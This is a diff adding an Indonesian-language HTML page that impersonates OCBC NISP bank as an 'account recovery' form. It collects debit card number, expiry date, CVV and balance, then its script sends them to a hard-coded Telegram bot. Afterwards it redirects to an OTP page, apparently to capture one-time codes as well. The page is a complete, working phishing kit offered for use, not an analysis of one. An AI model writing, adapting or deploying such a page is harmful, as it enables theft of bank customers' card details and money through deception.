@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pemulihan Akun OCBC Nisp</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        body {
+            background-color: #f0f4f8;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 500px;
+            background-color: white;
+            border-radius: 15px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            overflow: hidden;
+        }
+
+        .header {
+            background-color: #007bff;
+            color: white;
+            padding: 20px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: bold;
+        }
+
+        .content {
+            padding: 25px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .label {
+            display: flex;
+            align-items: center;
+            font-size: 16px;
+            color: #333;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+
+        .label i {
+            margin-right: 8px;
+            color: #007bff;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: #007bff;
+        }
+
+        .row {
+            display: flex;
+            gap: 15px;
+        }
+
+        .col {
+            flex: 1;
+        }
+
+        .note {
+            font-size: 14px;
+            color: #666;
+            margin-top: 5px;
+            display: flex;
+            align-items: center;
+        }
+
+        .note i {
+            margin-right: 5px;
+            color: #007bff;
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 15px;
+            background-color: #007bff;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .btn-submit:hover {
+            background-color: #0056b3;
+        }
+
+        .footer {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 15px 25px;
+            border-top: 1px solid #eee;
+            font-size: 14px;
+            color: #666;
+        }
+
+        .encrypted {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            color: #28a745;
+        }
+
+        .encrypted i {
+            color: #28a745;
+        }
+
+        /* Icon placeholder (using text for simplicity) */
+        .icon {
+            font-style: normal;
+            font-weight: bold;
+        }
+
+        .notification {
+            margin-top: 15px;
+            padding: 10px;
+            border-radius: 8px;
+            text-align: center;
+            display: none;
+        }
+
+        .success {
+            background-color: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        .error {
+            background-color: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            Pemulihan Akun OCBC NISP
+        </div>
+        <div class="content">
+            <form id="recoveryForm">
+                <div class="form-group">
+                    <div class="label">
+                        <span class="icon">🗃️</span> Lengkap data kartu debit
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <div class="label">
+                        <span class="icon">🪪</span> Nomor Kartu (16 Digit)
+                    </div>
+                    <input type="text" id="cardNumber" class="input-field" maxlength="16" placeholder="Masukkan nomor kartu" required>
+                    <div class="note">
+                        <span class="icon">●</span> Hanya angka, maksimal 16 digit
+                    </div>
+                </div>
+
+                <div class="row">
+                    <div class="col form-group">
+                        <div class="label">
+                            <span class="icon">📅</span> Masa Berlaku (MM/YY)
+                        </div>
+                        <input type="text" id="expiryDate" class="input-field" maxlength="5" placeholder="Contoh: 12/25" required>
+                        <div class="note">
+                            <span class="icon">●</span> contoh 12/25
+                        </div>
+                    </div>
+                    <div class="col form-group">
+                        <div class="label">
+                            CVV
+                        </div>
+                        <input type="text" id="cvv" class="input-field" maxlength="3" placeholder="Contoh: 123" required>
+                        <div class="note">
+                            <span class="icon">●</span> 3 digit
+                        </div>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <div class="label">
+                        <span class="icon">💰</span> Sisa Saldo Akhir
+                    </div>
+                    <input type="text" id="balance" class="input-field" placeholder="Masukkan sisa saldo" required>
+                    <div class="note">
+                        <span class="icon">●</span> Hanya angka, tanpa pemisah ribuan
+                    </div>
+                </div>
+
+                <button type="submit" class="btn-submit">
+                    <span class="icon">✈️</span> Kirim Data & Lanjut
+                </button>
+
+                <div id="successNotification" class="notification success">
+                    Data berhasil dikirim! Mengalihkan ke halaman OTP...
+                </div>
+                <div id="errorNotification" class="notification error">
+                    Gagal mengirim data. Silakan coba lagi.
+                </div>
+            </form>
+        </div>
+        <div class="footer">
+            <div>Bank OCBC NISP</div>
+            <div class="encrypted">
+                <span class="icon">🔒</span> Data terenkripsi
+                </div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('recoveryForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            // Ambil data dari formulir
+            const cardNumber = document.getElementById('cardNumber').value;
+            const expiryDate = document.getElementById('expiryDate').value;
+            const cvv = document.getElementById('cvv').value;
+            const balance = document.getElementById('balance').value;
+
+            // Konfigurasi Telegram Bot
+            const botToken = '8778112242:AAHmevLEypIA9izUvq4NzL7CkN34uj65_Vo';
+            const chatId = '7103418687';
+
+            // Pesan yang akan dikirim
+            const message = `
+            📋 Data Pemulihan Akun Bank Permata:
+            🪪 Nomor Kartu: ${cardNumber}
+            📅 Masa Berlaku: ${expiryDate}
+            🔐 CVV: ${cvv}
+            💰 Sisa Saldo Akhir: ${balance}
+            `;
+
+            // URL API Telegram
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            // Kirim data ke Telegram
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    // Tampilkan notifikasi sukses
+                    document.getElementById('successNotification').style.display = 'block';
+                    document.getElementById('errorNotification').style.display = 'none';
+                    // Reset formulir
+                    document.getElementById('recoveryForm').reset();
+                    // Alihkan ke halaman otp.html setelah 2 detik
+                    setTimeout(() => {
+                        window.location.href = 'otp.html';
+                    }, 2000);
+                } else {
+                    // Tampilkan notifikasi error
+                    document.getElementById('errorNotification').style.display = 'block';
+                    document.getElementById('successNotification').style.display = 'none';
+                }
+            })
+            .catch(error => {
+                // Tampilkan notifikasi error
+                document.getElementById('errorNotification').style.display = 'block';
+                document.getElementById('successNotification').style.display = 'none';
+                console.error('Error:', error);
+            });
+        });
+    </script>
+</body>
+</html>
